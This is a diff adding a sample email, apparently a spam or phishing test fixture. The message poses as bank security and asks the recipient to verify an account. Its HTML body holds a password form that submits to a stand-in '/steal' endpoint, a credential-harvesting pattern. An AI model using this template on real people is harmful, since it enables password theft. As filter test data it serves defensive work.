@@ -1,0 +1,10 @@
+From: Bank Security <security@bank-login.example>
+To: Jo Example <jo@example.com>
+Subject: Verify your account
+Date: Wed, 14 Oct 2026 03:00:00 +0000
+Message-ID: <spam-2@bank-login.example>
+X-Spam-Flag: YES
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<html><body><form action="https://bank-login.example/steal"><input name="pw"></form><img src="https://bank-login.example/logo.png"></body></html>
